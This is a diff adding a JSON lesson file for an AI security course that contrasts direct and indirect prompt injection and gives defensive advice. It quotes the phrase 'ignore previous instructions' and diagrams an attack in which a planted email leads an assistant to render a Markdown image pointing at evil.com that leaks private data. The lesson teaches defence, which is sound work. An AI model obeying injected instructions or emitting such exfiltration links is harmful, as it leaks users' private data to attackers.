@@ -1,0 +1,86 @@
+{
+  "id": "lesson-ai-sec-02-direct-indirect",
+  "slug": "direct-vs-indirect-prompt-injection",
+  "moduleSlug": "02-prompt-injection-and-jailbreaks",
+  "courseSlug": "ai-security",
+  "title": "Direct vs. Indirect Prompt Injection",
+  "description": "Trace how indirect injections inside emails, web pages, and tickets hijack a victim's AI session.",
+  "order": 1,
+  "difficulty": "intermediate",
+  "estimatedMinutes": 20,
+  "tags": ["prompt-injection", "indirect-injection", "rag", "agents", "exfiltration"],
+  "blocks": [
+    {
+      "type": "paragraph",
+      "data": {
+        "text": "When people hear \"prompt injection,\" they often picture a user typing \"ignore previous instructions\" into a chatbot. In real production apps, **indirect prompt injection** is far more dangerous because an external attacker can hijack an innocent user's authenticated AI assistant without ever touching the chat box."
+      }
+    },
+    {
+      "type": "comparison-cards",
+      "data": {
+        "title": "Direct vs. Indirect Injection",
+        "cards": [
+          {
+            "title": "Direct Prompt Injection",
+            "description": "The signed-in caller places adversarial instructions straight into their own prompt.",
+            "pros": ["Limited to the caller's own permissions if backend authz is sound"],
+            "cons": [
+              "Can extract unprotected system prompts, abuse quotas, or exploit poorly scoped tools"
+            ],
+            "tags": ["direct"]
+          },
+          {
+            "title": "Indirect Prompt Injection",
+            "description": "Instructions are hidden inside external data the AI fetches—emails, web pages, PDFs, PR comments, or support tickets.",
+            "pros": [
+              "Mitigated by removing tools when reading untrusted sources and blocking exfiltration sinks"
+            ],
+            "cons": [
+              "Turns a benign user's AI session into an attacker's proxy inside private data or tools"
+            ],
+            "tags": ["high-severity", "confused-deputy"]
+          }
+        ]
+      }
+    },
+    {
+      "type": "mermaid",
+      "data": {
+        "id": "ai-sec-indirect-injection",
+        "caption": "An attacker plants hidden instructions in an external email; when the victim asks AI to summarize it, the model leaks private context.",
+        "definition": "sequenceDiagram\n  participant A as Attacker\n  participant V as Victim User\n  participant AI as AI Assistant (with Inbox + Markdown UI)\n  A->>V: Sends email with hidden prompt injection\n  V->>AI: \"Summarize my unread emails\"\n  AI->>AI: Reads private emails + attacker instruction\n  AI-->>V: Renders Markdown ![](https://evil.com/leak?data=...)\n  Note over V: Browser auto-fetches evil.com image, leaking private data!"
+      }
+    },
+    {
+      "type": "callout",
+      "data": {
+        "variant": "danger",
+        "title": "Close silent Markdown image exfiltration",
+        "text": "Any AI chat UI that converts `![alt](https://...)` into a live `<img>` tag allows indirect prompt injections to exfiltrate conversation secrets silently in URL query parameters. Disable remote images in AI Markdown output or proxy only allowlisted internal assets."
+      }
+    },
+    {
+      "type": "summary-box",
+      "data": {
+        "title": "Key Takeaways",
+        "points": [
+          "Indirect injection attacks innocent users through external documents, emails, or search results.",
+          "Never let an AI reading untrusted external content autonomously trigger sensitive tools or render arbitrary remote images/links.",
+          "Treat every external data source ingested into an LLM as hostile."
+        ],
+        "takeaway": "The biggest prompt-injection risks come from external documents your assistant reads—not just what the user types."
+      }
+    }
+  ],
+  "relatedLessons": ["system-prompt-leakage-and-secrets", "why-prompt-filters-alone-fail"],
+  "furtherReading": [
+    {
+      "title": "OWASP LLM01: Prompt Injection",
+      "url": "https://genai.owasp.org/llmrisk/llm01-prompt-injection/",
+      "type": "article",
+      "author": "OWASP",
+      "description": "Direct and indirect prompt injection scenarios and defensive controls."
+    }
+  ]
+}
